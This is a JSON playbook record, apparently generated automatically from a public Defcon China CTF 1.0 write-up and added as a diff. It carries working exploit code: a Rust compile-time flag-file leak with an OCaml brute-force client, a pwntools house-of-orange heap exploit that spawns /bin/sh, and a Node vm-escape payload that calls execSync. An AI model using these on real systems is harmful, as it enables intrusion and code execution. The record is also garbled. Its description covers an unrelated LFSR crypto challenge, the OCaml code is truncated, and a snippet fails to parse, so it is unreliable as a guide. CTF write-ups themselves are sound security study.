@@ -1,0 +1,272 @@
+{
+  "id": "r3kapig-writeup-a6555a603879",
+  "technique_id": "TECH-FFDE5304143119DF",
+  "name": "Defcon China CTF(BCTF) 1.0 Writeup",
+  "category": "pwn",
+  "schema_category": "pwn",
+  "subcategory": "kernel",
+  "platform": "20190601 Defconchina",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "https"
+  ],
+  "technologies": [
+    "Node.js",
+    "Python",
+    "Java",
+    "Rust"
+  ],
+  "description": "Fast correlation attack based on LFSR sampling is investigated. The geffe generator is used to carry out fast correlation attacks, but all three LFSRs are sampled. Firstly, you need to do a fast correlation attack to establish the equation. Secondly, the sampling sequence is need to be reversed to the original sequence.The chaotic sequence established by fast correlation attack is related to the first and third sampling sequence respectively. All three LFSRs use primitive polynomials, which are not decomposable and can not use decomposition attack. After fast correlation attack, we use anti-sampling to find the initial state, which is flag.",
+  "concept": "Fast correlation attack based on LFSR sampling is investigated. The geffe generator is used to carry out fast correlation attacks, but all three LFSRs are sampled. Firstly, you need to do a fast correlation attack to establish the equation. Secondly, the sampling sequence is need to be reversed to the original sequence.The chaotic sequence established by fast correlation attack is related to the first and third sampling sequence respectively. All three LFSRs use primitive polynomials, which are not decomposable and can not use decomposition attack. After fast correlation attack, we use anti-sampling to find the initial state, which is flag.",
+  "objective": "Reproduce the documented solution for Defcon China CTF(BCTF) 1.0 Writeup and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Ruscas",
+    "Ruscas (command 2)",
+    "echos",
+    "echos (command 2)"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "r3kapig/writeup",
+    "url": "https://github.com/r3kapig/writeup/blob/619a9df412a98292627d4be46010065fe09f50b5/20190601-defconchina/README.md",
+    "author": "r3kapig",
+    "license": "not stated",
+    "path": "20190601-defconchina/README.md",
+    "commit": "619a9df412a98292627d4be46010065fe09f50b5",
+    "retrieved_at": "2026-11-26T11:05:50.385121+00:00",
+    "content_sha256": "5e23a45f9cdd453532e05a4ad2417a88f5eed8e49fa510be27c72bda9a36ad4d",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "3ea3ebbf70a85607e19cbfdfbb4d076db16fa2c92c0ca807ba4fecbd7609a0fe",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 0,
+      "failed": 1,
+      "skipped": 2,
+      "failures": [
+        {
+          "step": 4,
+          "kind": "python",
+          "error": "python: SyntaxError: Missing parentheses in call to 'print'. Did you mean print(...)? (<step-4>, line 47)"
+        }
+      ]
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/r3kapig/writeup/blob/619a9df412a98292627d4be46010065fe09f50b5/20190601-defconchina/README.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/r3kapig/writeup/blob/619a9df412a98292627d4be46010065fe09f50b5/20190601-defconchina/README.md"
+  ],
+  "source_repository": "r3kapig/writeup",
+  "author": "r3kapig",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 0/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T11:05:50.385189+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "Defcon China CTF(BCTF) 1.0 Writeup",
+      "encoding",
+      "20190601 Defconchina"
+    ],
+    "services": [
+      "https"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "ruscas",
+      "phase": "analysis",
+      "title": "Ruscas",
+      "action": "Complete solution (in Ocaml :P) using binary search:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "//! # Intro\n//!\n//! Compile using `rustc -O`, report wrong if result is less than 0\n//! else all report normal.\n//!\n//! Core idea is to using internal compiler bug to distinguish between\n//! true and false. \n//!\n//! # Key Points\n//!\n//! There are multiple parts that I intended to test the players:\n//!\n//! - \"include_bytes!\" macro that can get arbitrary file content at the\n//!   compile time\n//!\n//! - const fn calculation, which the only distinguishable implemented\n//!   [arithmetic feature](https://github.com/rust-lang/rust/issues/53718) \n//!   is the \"is_negative\" and \"is_positive\" on integer type.\n//!\n//! - use inline assembly bug to make it possible to be optimized away\n//!   without triggering. There's a lot of ICE (internal compiler error)\n//!   to trigger, however, not all of them is good enough to handle this\n//!   case. For example, the borrow checker bug will panic before the\n//!   dead code elimination happens, so it will panic wherever you put it.\n//!\n//! # Intention\n//!\n//! Original intention is to \"attack the online judge services with Rust\".\n//! This comes to me as I search throw `Rust` stdlib's documentation and\n//! find out \"include_*\" functions that work at compile time. Most online\n//! judge systems can tell you if you program successfully compiles, these\n//! functions may allow potential attacking to read arbitrary contents.\n//!\n//!\n//! # Potential Problems\n//!\n//! There might be potential unintended solutions possible.\n//! One that is already encountered and considered is that one can leverage\n//! the constant checker to get a different result when compiling.\n//!\n//! For example, it is possible to make it not compilable given\n//! `(FLAG_BYTE as u32 - b'g' as u32) as i32` as if the FLAG_BYTE is `f`,\n//! this will cause an overflow in constant which will be prevented by compiler.\n//!\n//! Since this case will only cause the compiler to fail instead of error,\n//! the return value is 1 instead of other minus values. So as a counter measure,\n//! I changed the return value check part to be \"more than 0x7f (less than 0) or not\".\n//!\n//! Still, I'm not 100 percent sure if there exists any other unintended solutions.\n#![feature(const_fn, asm)]\n\n/// This will get one byte out of flag, compare it with different bytes to get\n/// the whole flag\nconst VALUE: i32 = (include_bytes!(\"./flag\")[0] - b'g') as i32;\n\nconst fn guess() -> bool {\n    VALUE.is_negative() // false\n}\n\nextern fn test() {}\n\nfn main() {\n    // Use this difference to get to know flag\n    if guess() {\n        // optimize away\n    } else {\n        // compiles\n        unsafe { asm!(\"call $0\" :: \"i\"(test) :: \"intel\"); }\n    }\n}",
+      "language": "rust",
+      "tool": "",
+      "expected": "",
+      "next_step": "echos",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "ruscas-command-2",
+      "phase": "analysis",
+      "title": "Ruscas (command 2)",
+      "action": "Complete solution (in Ocaml :P) using binary search:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "(* usage: ocaml unix.cma str.cma exp.ml *)\nopen Unix\n\nlet connect_service addr port =\n    let inet_addr = (gethostbyname addr).h_addr_list.(0) in\n    let sockaddr = ADDR_INET (inet_addr, port) in\n    let sock = socket PF_INET SOCK_STREAM 0 in\n    connect sock sockaddr;\n    let outchan = out_channel_of_descr sock in\n    let inchan = in_channel_of_descr sock in\n    (inchan, outchan)\n\nlet done_regexp = Str.regexp \"Done\"\n\n(** generate exploit Rust code *)\nlet gen_exploit_code index ch = \n    Printf.sprintf \"#![feature(const_fn, asm)]\n\nconst VALUE: i32 = (include_bytes!(\\\"/flag\\\")[%d] as i8 - b'\\\\x%02x' as i8) as i32;\n\nconst fn guess() -> bool {\n    VALUE.is_negative()\n}\n\nextern fn test() {}\n\nfn main() {\n    if guess() {\n    } else {\n        unsafe { asm!(\\\"call $0\\\" :: \\\"i\\\"(test) :: \\\"intel\\\"); }\n    }\n}\nEOF\n\" index ch\n\n(**\n * check if is less than character ch\n *)\nlet is_less index ch ~host ~port =\n    let pass_hint inchan =\n        for i = 1 to 4 do\n            input_line inchan |> ignore;\n            done in\n    let inchan, outchan =\n        connect_service host port in\n    begin\n        pass_hint inchan;\n        let code = gen_exploit_code index ch in\n        begin\n            (* print_endline (\"sending: \" ^ code); *)\n            output_string outchan code;\n            flush outchan;\n            input_line inchan |> ignore; (* compiling... *)\n            let res = input_line inchan in\n            begin\n                print_endline res;\n            if Str.string_match done_regexp res 0 then\n                true\n            else\n                false\n            end\n        end\n    end\n\n(**\n * bruteforce particular index\n *)\nlet bruteforce index ~host ~port =\n    let rec binary_search_bruteforce index left right =\n        if left \n        Char.chr |>\n        String.make 1 |>\n        fun x -> begin\n            print_endline (\"cur: \" ^ cur ^ x);\n            getflag (cur ^ x) ~host ~port\n        end\n    else\n        cur\n    end\n\nlet () =\n    print_endline \"start\";\n    getflag \"\" ~host:\"localhost\" ~port:50806 |>\n        print_endline;\n;;",
+      "language": "ocaml",
+      "tool": "",
+      "expected": "",
+      "next_step": "echos",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "echos",
+      "phase": "analysis",
+      "title": "echos",
+      "action": "1. program info this challenge is modified base the SUCTF 2018's noend challenge. The detail information of noend is in the Neo God's blog. In this chanllenge, I add the following code to prevent the noend's solution. 2. bug The bug is still same with the noend. when malloc fail, it can cause arbitrary-address-wrrite-zeo. 3. exploit The leak is easy, and I will skip that part. when call malloc, when the main_arean region is not enough, it will use mmap to map a region which is close to the libc\n\nDocumented artifact:\nif(s)\n{\n    int is_main_arena = (*(unsigned long long*)(s-8))&0x4;\n    if(is_main_arena != 0)\n    {\n        exit(0);\n    }\n}",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "speedapp2",
+      "fallback": "when malloc fail, it can cause arbitrary-address-wrrite-zeo.",
+      "risk": "low"
+    },
+    {
+      "id": "echos-command-2",
+      "phase": "analysis",
+      "title": "echos (command 2)",
+      "action": "1. program info this challenge is modified base the SUCTF 2018's noend challenge. The detail information of noend is in the Neo God's blog. In this chanllenge, I add the following code to prevent the noend's solution. 2. bug The bug is still same with the noend. when malloc fail, it can cause arbitrary-address-wrrite-zeo. 3. exploit The leak is easy, and I will skip that part. when call malloc, when the main_arean region is not enough, it will use mmap to map a region which is close to the libc",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\n\ncontext.terminal = ['guake', '-n', os.getcwd(), '-e']\ncontext.log_level = 'debug'\npc='./echos'\n#libc=ELF('/lib/x86_64-linux-gnu/libc.so.6')\nlibc = ELF('./libc-2.23.so')\n\ndef ru(a):\n    p.recvuntil(a)\n\ndef sa(a,b):\n    p.sendafter(a,b)\n\ndef sla(a,b):\n    p.sendlineafter(a,b)\n\ndef echo(size,content):\n    p.sendline(str(size))\n    sleep(1)\n    p.send(content)\n    k=p.recvline()\n    return k\n\ndef pad(n):\n    return '0'*n\n\ndef house_of_orange(libc,libc_addr):\n    _IO_str_jumps_addr = libc_addr + libc.symbols['sys_sigabbrev'] + 0x1940\n    payload = p64(0xfffffffffffffffe) + p64(0x61) + pad(8) + p64(libc_addr + libc.symbols['_IO_list_all']-0x10)\n    payload+= p64(2) + p64(3) + pad(8) + p64(libc_addr + libc.search('/bin/sh').next())\n    payload+= pad(0x80)\n    payload+= p64(0xffffffffffffffff) + pad(0x10) + p64(_IO_str_jumps_addr-0x8)\n    payload+= pad(8) + p64(libc_addr + libc.symbols['system'])\n    return payload\n\ndef hack():\n    base = 0x0000555555554000\n    echo(0x38,'A'*8)\n    echo(0x28,'A'*8)\n    echo(0x48,'A'*8)\n    echo(0x7f,'A'*8)\n    k=echo(0x28,'A'*8)\n    leak_value =u64(k[8:16])\n    print (hex(leak_value))\n    libc_base=leak_value-0x3c4b78\n    print 'libc_base:', hex(libc_base)\n    size = libc_base&0xfff000-0x1000\n    io_list_all = libc.symbols['_IO_list_all']+libc_base\n    print 'IO_list_all:', hex(io_list_all)\n    pading = ((io_list_all&0xff)+0x10)*'a'\n\n    if (io_list_all&0xffffffffff000000) != (libc_base&0xffffffffff000000):\n        print('fail, try again')\n        return\n    echo(size, pading+house_of_orange(libc, libc_base))\n\n    if size < 0x200000:\n        echo(size, pading+house_of_orange(libc, libc_base))\n\n    echo(0x90,'A'*8)\n    echo(0x28,'A'*8)\n    echo(0x90,'A'*8)\n    p.sendline(str(io_list_all+2))\n    sleep(1)\n    p.sendline(str(io_list_all+3))\n    sleep(1)\n    print 'io_list_all:', hex(io_list_all)\n\n    p.clean()\n    main_arena = libc_base + 0x3c4b20\n\n    p.sendline(str(main_arena+0x70+1)) #unsort bin\n    sleep(1)\n    p.sendline(str(main_arena+0x70+1)) #unsort bin\n    p.interactive()\n\np = process(pc)\nhack()",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "speedapp2",
+      "fallback": "when malloc fail, it can cause arbitrary-address-wrrite-zeo.",
+      "risk": "low"
+    },
+    {
+      "id": "speedapp2",
+      "phase": "analysis",
+      "title": "speedapp2",
+      "action": "This part is normal and interesting web challenge. Just review the code, and you will find the following problems. Blind nosql injection to get admin username. Fake jwt authentication based on username and leaked token. Node vm library escape to RCE. The last two is easily to exploit if you debug and test it locally, so the first and important one is to privilege by sql injection. Intended solution is to blind sql injection in /api/user/login to get username. In addition, you should send request\n\nDocumented artifact:\nthis.constructor.constructor('return this.process')().mainModule.require('child_process').execSync('ls /').toString()",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "plain",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "ruscas",
+      "phase": "analysis",
+      "title": "Ruscas",
+      "action": "Complete solution (in Ocaml :P) using binary search:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "//! # Intro\n//!\n//! Compile using `rustc -O`, report wrong if result is less than 0\n//! else all report normal.\n//!\n//! Core idea is to using internal compiler bug to distinguish between\n//! true and false. \n//!\n//! # Key Points\n//!\n//! There are multiple parts that I intended to test the players:\n//!\n//! - \"include_bytes!\" macro that can get arbitrary file content at the\n//!   compile time\n//!\n//! - const fn calculation, which the only distinguishable implemented\n//!   [arithmetic feature](https://github.com/rust-lang/rust/issues/53718) \n//!   is the \"is_negative\" and \"is_positive\" on integer type.\n//!\n//! - use inline assembly bug to make it possible to be optimized away\n//!   without triggering. There's a lot of ICE (internal compiler error)\n//!   to trigger, however, not all of them is good enough to handle this\n//!   case. For example, the borrow checker bug will panic before the\n//!   dead code elimination happens, so it will panic wherever you put it.\n//!\n//! # Intention\n//!\n//! Original intention is to \"attack the online judge services with Rust\".\n//! This comes to me as I search throw `Rust` stdlib's documentation and\n//! find out \"include_*\" functions that work at compile time. Most online\n//! judge systems can tell you if you program successfully compiles, these\n//! functions may allow potential attacking to read arbitrary contents.\n//!\n//!\n//! # Potential Problems\n//!\n//! There might be potential unintended solutions possible.\n//! One that is already encountered and considered is that one can leverage\n//! the constant checker to get a different result when compiling.\n//!\n//! For example, it is possible to make it not compilable given\n//! `(FLAG_BYTE as u32 - b'g' as u32) as i32` as if the FLAG_BYTE is `f`,\n//! this will cause an overflow in constant which will be prevented by compiler.\n//!\n//! Since this case will only cause the compiler to fail instead of error,\n//! the return value is 1 instead of other minus values. So as a counter measure,\n//! I changed the return value check part to be \"more than 0x7f (less than 0) or not\".\n//!\n//! Still, I'm not 100 percent sure if there exists any other unintended solutions.\n#![feature(const_fn, asm)]\n\n/// This will get one byte out of flag, compare it with different bytes to get\n/// the whole flag\nconst VALUE: i32 = (include_bytes!(\"./flag\")[0] - b'g') as i32;\n\nconst fn guess() -> bool {\n    VALUE.is_negative() // false\n}\n\nextern fn test() {}\n\nfn main() {\n    // Use this difference to get to know flag\n    if guess() {\n        // optimize away\n    } else {\n        // compiles\n        unsafe { asm!(\"call $0\" :: \"i\"(test) :: \"intel\"); }\n    }\n}",
+      "language": "rust",
+      "tool": "",
+      "expected": "",
+      "next_step": "echos",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "ruscas-command-2",
+      "phase": "analysis",
+      "title": "Ruscas (command 2)",
+      "action": "Complete solution (in Ocaml :P) using binary search:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "(* usage: ocaml unix.cma str.cma exp.ml *)\nopen Unix\n\nlet connect_service addr port =\n    let inet_addr = (gethostbyname addr).h_addr_list.(0) in\n    let sockaddr = ADDR_INET (inet_addr, port) in\n    let sock = socket PF_INET SOCK_STREAM 0 in\n    connect sock sockaddr;\n    let outchan = out_channel_of_descr sock in\n    let inchan = in_channel_of_descr sock in\n    (inchan, outchan)\n\nlet done_regexp = Str.regexp \"Done\"\n\n(** generate exploit Rust code *)\nlet gen_exploit_code index ch = \n    Printf.sprintf \"#![feature(const_fn, asm)]\n\nconst VALUE: i32 = (include_bytes!(\\\"/flag\\\")[%d] as i8 - b'\\\\x%02x' as i8) as i32;\n\nconst fn guess() -> bool {\n    VALUE.is_negative()\n}\n\nextern fn test() {}\n\nfn main() {\n    if guess() {\n    } else {\n        unsafe { asm!(\\\"call $0\\\" :: \\\"i\\\"(test) :: \\\"intel\\\"); }\n    }\n}\nEOF\n\" index ch\n\n(**\n * check if is less than character ch\n *)\nlet is_less index ch ~host ~port =\n    let pass_hint inchan =\n        for i = 1 to 4 do\n            input_line inchan |> ignore;\n            done in\n    let inchan, outchan =\n        connect_service host port in\n    begin\n        pass_hint inchan;\n        let code = gen_exploit_code index ch in\n        begin\n            (* print_endline (\"sending: \" ^ code); *)\n            output_string outchan code;\n            flush outchan;\n            input_line inchan |> ignore; (* compiling... *)\n            let res = input_line inchan in\n            begin\n                print_endline res;\n            if Str.string_match done_regexp res 0 then\n                true\n            else\n                false\n            end\n        end\n    end\n\n(**\n * bruteforce particular index\n *)\nlet bruteforce index ~host ~port =\n    let rec binary_search_bruteforce index left right =\n        if left \n        Char.chr |>\n        String.make 1 |>\n        fun x -> begin\n            print_endline (\"cur: \" ^ cur ^ x);\n            getflag (cur ^ x) ~host ~port\n        end\n    else\n        cur\n    end\n\nlet () =\n    print_endline \"start\";\n    getflag \"\" ~host:\"localhost\" ~port:50806 |>\n        print_endline;\n;;",
+      "language": "ocaml",
+      "tool": "",
+      "expected": "",
+      "next_step": "echos",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "echos",
+      "phase": "analysis",
+      "title": "echos",
+      "action": "1. program info this challenge is modified base the SUCTF 2018's noend challenge. The detail information of noend is in the Neo God's blog. In this chanllenge, I add the following code to prevent the noend's solution. 2. bug The bug is still same with the noend. when malloc fail, it can cause arbitrary-address-wrrite-zeo. 3. exploit The leak is easy, and I will skip that part. when call malloc, when the main_arean region is not enough, it will use mmap to map a region which is close to the libc\n\nDocumented artifact:\nif(s)\n{\n    int is_main_arena = (*(unsigned long long*)(s-8))&0x4;\n    if(is_main_arena != 0)\n    {\n        exit(0);\n    }\n}",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "speedapp2",
+      "fallback": "when malloc fail, it can cause arbitrary-address-wrrite-zeo.",
+      "risk": "low"
+    },
+    {
+      "id": "echos-command-2",
+      "phase": "analysis",
+      "title": "echos (command 2)",
+      "action": "1. program info this challenge is modified base the SUCTF 2018's noend challenge. The detail information of noend is in the Neo God's blog. In this chanllenge, I add the following code to prevent the noend's solution. 2. bug The bug is still same with the noend. when malloc fail, it can cause arbitrary-address-wrrite-zeo. 3. exploit The leak is easy, and I will skip that part. when call malloc, when the main_arean region is not enough, it will use mmap to map a region which is close to the libc",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\n\ncontext.terminal = ['guake', '-n', os.getcwd(), '-e']\ncontext.log_level = 'debug'\npc='./echos'\n#libc=ELF('/lib/x86_64-linux-gnu/libc.so.6')\nlibc = ELF('./libc-2.23.so')\n\ndef ru(a):\n    p.recvuntil(a)\n\ndef sa(a,b):\n    p.sendafter(a,b)\n\ndef sla(a,b):\n    p.sendlineafter(a,b)\n\ndef echo(size,content):\n    p.sendline(str(size))\n    sleep(1)\n    p.send(content)\n    k=p.recvline()\n    return k\n\ndef pad(n):\n    return '0'*n\n\ndef house_of_orange(libc,libc_addr):\n    _IO_str_jumps_addr = libc_addr + libc.symbols['sys_sigabbrev'] + 0x1940\n    payload = p64(0xfffffffffffffffe) + p64(0x61) + pad(8) + p64(libc_addr + libc.symbols['_IO_list_all']-0x10)\n    payload+= p64(2) + p64(3) + pad(8) + p64(libc_addr + libc.search('/bin/sh').next())\n    payload+= pad(0x80)\n    payload+= p64(0xffffffffffffffff) + pad(0x10) + p64(_IO_str_jumps_addr-0x8)\n    payload+= pad(8) + p64(libc_addr + libc.symbols['system'])\n    return payload\n\ndef hack():\n    base = 0x0000555555554000\n    echo(0x38,'A'*8)\n    echo(0x28,'A'*8)\n    echo(0x48,'A'*8)\n    echo(0x7f,'A'*8)\n    k=echo(0x28,'A'*8)\n    leak_value =u64(k[8:16])\n    print (hex(leak_value))\n    libc_base=leak_value-0x3c4b78\n    print 'libc_base:', hex(libc_base)\n    size = libc_base&0xfff000-0x1000\n    io_list_all = libc.symbols['_IO_list_all']+libc_base\n    print 'IO_list_all:', hex(io_list_all)\n    pading = ((io_list_all&0xff)+0x10)*'a'\n\n    if (io_list_all&0xffffffffff000000) != (libc_base&0xffffffffff000000):\n        print('fail, try again')\n        return\n    echo(size, pading+house_of_orange(libc, libc_base))\n\n    if size < 0x200000:\n        echo(size, pading+house_of_orange(libc, libc_base))\n\n    echo(0x90,'A'*8)\n    echo(0x28,'A'*8)\n    echo(0x90,'A'*8)\n    p.sendline(str(io_list_all+2))\n    sleep(1)\n    p.sendline(str(io_list_all+3))\n    sleep(1)\n    print 'io_list_all:', hex(io_list_all)\n\n    p.clean()\n    main_arena = libc_base + 0x3c4b20\n\n    p.sendline(str(main_arena+0x70+1)) #unsort bin\n    sleep(1)\n    p.sendline(str(main_arena+0x70+1)) #unsort bin\n    p.interactive()\n\np = process(pc)\nhack()",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "speedapp2",
+      "fallback": "when malloc fail, it can cause arbitrary-address-wrrite-zeo.",
+      "risk": "low"
+    },
+    {
+      "id": "speedapp2",
+      "phase": "analysis",
+      "title": "speedapp2",
+      "action": "This part is normal and interesting web challenge. Just review the code, and you will find the following problems. Blind nosql injection to get admin username. Fake jwt authentication based on username and leaked token. Node vm library escape to RCE. The last two is easily to exploit if you debug and test it locally, so the first and important one is to privilege by sql injection. Intended solution is to blind sql injection in /api/user/login to get username. In addition, you should send request\n\nDocumented artifact:\nthis.constructor.constructor('return this.process')().mainModule.require('child_process').execSync('ls /').toString()",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "plain",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "burpsuite",
+    "curl",
+    "python",
+    "pwntools",
+    "strings",
+    "file",
+    "ida"
+  ],
+  "playbook_type": "technique",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T11:05:50.564293+00:00",
+  "updated_at": "2026-11-27T17:30:19.187299+00:00"
+}
